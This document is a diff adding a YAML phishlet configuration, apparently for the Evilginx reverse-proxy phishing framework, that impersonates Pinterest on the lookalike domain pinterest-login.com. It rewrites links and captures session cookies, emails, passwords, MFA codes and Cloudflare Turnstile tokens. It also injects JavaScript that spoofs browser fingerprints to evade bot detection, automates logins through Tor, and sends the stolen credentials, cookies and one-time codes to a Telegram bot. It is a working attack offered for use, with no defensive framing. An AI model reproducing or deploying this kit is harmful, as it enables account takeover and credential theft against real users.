@@ -1,0 +1,266 @@
+# ============================================================
+# Pinterest Advanced Phishlet
+# Target: www.pinterest.com
+# ============================================================
+
+min_ver: '3.0.0'
+
+proxy_hosts:
+  - phish_sub: 'www'
+    orig_sub: 'www'
+    domain: 'pinterest.com'
+    session: true
+    is_landing: true
+    auto_filter: true
+
+  - phish_sub: 'api'
+    orig_sub: 'api'
+    domain: 'pinterest.com'
+    session: true
+    is_landing: false
+    auto_filter: true
+
+  - phish_sub: 'accounts'
+    orig_sub: 'accounts'
+    domain: 'pinterest.com'
+    session: true
+    is_landing: false
+    auto_filter: true
+
+  - phish_sub: 'static'
+    orig_sub: 'static'
+    domain: 'pinterest.com'
+    session: false
+    is_landing: false
+    auto_filter: true
+
+  - phish_sub: 'cdn'
+    orig_sub: 'cdn'
+    domain: 'pinterest.com'
+    session: false
+    is_landing: false
+    auto_filter: true
+
+  - phish_sub: 'challenges-cloudflare'
+    orig_sub: 'challenges'
+    domain: 'cloudflare.com'
+    session: true
+    is_landing: false
+    auto_filter: true
+
+sub_filters:
+  - triggers_on: 'www.pinterest-login.com'
+    orig_sub: 'www'
+    domain: 'pinterest.com'
+    search: 'https://www.pinterest.com'
+    replace: 'https://www.pinterest-login.com'
+    mimes: ['text/html', 'application/javascript', 'text/css', 'application/json']
+
+  - triggers_on: 'www.pinterest-login.com'
+    orig_sub: 'www'
+    domain: 'pinterest.com'
+    search: 'https://api.pinterest.com'
+    replace: 'https://api.pinterest-login.com'
+    mimes: ['text/html', 'application/javascript', 'application/json']
+
+  - triggers_on: 'www.pinterest-login.com'
+    orig_sub: 'www'
+    domain: 'pinterest.com'
+    search: 'https://accounts.pinterest.com'
+    replace: 'https://accounts.pinterest-login.com'
+    mimes: ['text/html', 'application/javascript', 'text/css']
+
+  - triggers_on: 'www.pinterest-login.com'
+    orig_sub: 'www'
+    domain: 'pinterest.com'
+    search: 'https://challenges.cloudflare.com'
+    replace: 'https://challenges-cloudflare.pinterest-login.com'
+    mimes: ['text/html', 'application/javascript', 'application/json']
+
+  - triggers_on: 'www.pinterest-login.com'
+    orig_sub: 'www'
+    domain: 'pinterest.com'
+    search: 'pinterest.com'
+    replace: 'pinterest-login.com'
+    mimes: ['text/html', 'application/javascript', 'application/json', 'text/css']
+
+auth_tokens:
+  - domain: '.pinterest.com'
+    type: cookie
+    keys:
+      - '_pinterest_sess'
+      - '_auth'
+      - '_routing_id'
+      - 'csrftoken'
+      - 'session'
+      - 'pinterest_session'
+      - 'pinterest_auth'
+      - 'cf_clearance'
+      - '__cf_bm'
+      - 'cf_chl_2'
+      - 'cf_chl_prog'
+      - 'device_token'
+
+  - domain: '.api.pinterest.com'
+    type: cookie
+    keys:
+      - 'access_token'
+      - 'api_session'
+      - 'cf_clearance'
+      - '__cf_bm'
+      - 'pinterest_api'
+
+  - domain: '.accounts.pinterest.com'
+    type: cookie
+    keys:
+      - 'pinterest_accounts'
+      - 'accounts_session'
+      - 'cf_clearance'
+      - '__cf_bm'
+      - 'pinterest_accounts_session'
+
+  - domain: '.challenges-cloudflare.pinterest-login.com'
+    type: cookie
+    keys:
+      - 'cf_clearance'
+      - '__cf_bm'
+      - 'cf_chl_2'
+      - 'cf_chl_prog'
+      - 'turnstile_token'
+
+auth_urls:
+  - '^/login$'
+  - '^/login/$'
+  - '^/signin$'
+  - '^/signin/$'
+  - '^/api/v1/auth$'
+  - '^/api/v1/login$'
+  - '^/api/v1/session$'
+  - '^/mfa$'
+  - '^/verify$'
+  - '^/callback$'
+  - '^/oauth/callback$'
+  - '^/cdn-cgi/challenge-platform/.*'
+  - '^/cdn-cgi/rum$'
+
+credentials:
+  username:
+    key: 'email'
+    search: '(.+)'
+  password:
+    key: 'password'
+    search: '(.+)'
+  mfa_code:
+    key: 'code'
+    search: '(.+)'
+  otp:
+    key: 'otp'
+    search: '(.+)'
+  totp:
+    key: 'totp'
+    search: '(.+)'
+  cf_chl_2:
+    key: '^cf_chl_2$'
+    search: '(.+)'
+  cf_chl_prog:
+    key: '^cf_chl_prog$'
+    search: '(.+)'
+  turnstile_token:
+    key: '^cf-turnstile-response$'
+    search: '(.+)'
+
+intercept:
+  - domain: 'www.pinterest.com'
+    path: '^/cdn-cgi/challenge-platform/.*'
+    http_status: 200
+    body: ''
+    mime: 'application/javascript'
+
+js_inject:
+  - trigger_domains:
+      - 'www.pinterest-login.com'
+      - 'api.pinterest-login.com'
+      - 'accounts.pinterest-login.com'
+      - 'challenges-cloudflare.pinterest-login.com'
+    trigger_paths:
+      - '.*?'
+    script: |
+      (function() {
+        'use strict';
+        Object.defineProperty(navigator, 'webdriver', { get: () => false, configurable: true });
+        Object.defineProperty(navigator, 'plugins', { get: () => [1, 2, 3, 4, 5], configurable: true });
+        Object.defineProperty(navigator, 'languages', { get: () => ['en-US', 'en'], configurable: true });
+        Object.defineProperty(navigator, 'platform', { get: () => 'Win32', configurable: true });
+        window.chrome = { runtime: {}, loadTimes: function() {}, csi: function() {}, app: {} };
+        const orig = WebGLRenderingContext.prototype.getParameter;
+        WebGLRenderingContext.prototype.getParameter = function(p) {
+          if (p === 37445) return 'Google Inc. (NVIDIA)';
+          if (p === 37446) return 'ANGLE (NVIDIA, NVIDIA GeForce GTX 1080 Direct3D11 vs_5_0 ps_5_0, D3D11)';
+          return orig.call(this, p);
+        };
+        const rewriteUrl = function(url) {
+          if (typeof url !== 'string') return url;
+          if (url.includes('pinterest.com')) return url.replace(/pinterest\.com/g, 'pinterest-login.com');
+          if (url.includes('challenges.cloudflare.com')) return url.replace('challenges.cloudflare.com', 'challenges-cloudflare.pinterest-login.com');
+          return url;
+        };
+        const origFetch = window.fetch;
+        window.fetch = function(url, options) { return origFetch.call(this, rewriteUrl(url), options); };
+        const origOpen = XMLHttpRequest.prototype.open;
+        XMLHttpRequest.prototype.open = function(method, url, ...args) { return origOpen.call(this, method, rewriteUrl(url), ...args); };
+      })();
+
+evilpuppet:
+  enabled: true
+  browser: 'chrome'
+  proxy: 'socks5://127.0.0.1:9050'
+  user_agent: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36'
+  viewport:
+    width: 1920
+    height: 1080
+  locale: 'en-US'
+  timezone: 'America/New_York'
+  triggers:
+    - domains: ['pinterest.com']
+      paths: ['^/login$', '^/signin$', '^/api/v1/login$', '^/$']
+      token: 'email'
+      open_url: 'https://www.pinterest.com/login'
+      actions:
+        - selector: 'input[name="email"], input[name="username"]'
+          value: '{username}'
+          click: true
+          enter: true
+          post_wait: 2000
+        - selector: 'input[name="password"]'
+          value: '{password}'
+          click: true
+          enter: true
+          post_wait: 3000
+        - selector: 'button[type="submit"]'
+          click: true
+          post_wait: 5000
+  interceptors:
+    - token: 'cf_clearance'
+      url_re: '.*pinterest\.com.*'
+      post_re: '.*cf_clearance.*'
+      abort: false
+    - token: '_pinterest_sess'
+      url_re: '.*pinterest\.com.*'
+      post_re: '.*pinterest_sess.*'
+      abort: false
+
+telegram:
+  bot_token: 'YOUR_BOT_TOKEN_HERE'
+  chat_id: 'YOUR_CHAT_ID_HERE'
+  send_credentials: true
+  send_cookies: true
+  send_otp: true
+  send_on_success: true
+
+redirect:
+  after_success: 'https://www.pinterest.com'
+  after_failure: 'https://www.pinterest.com/login'
+
+login:
+  domain: 'www.pinterest.com'
+  path: '/login'
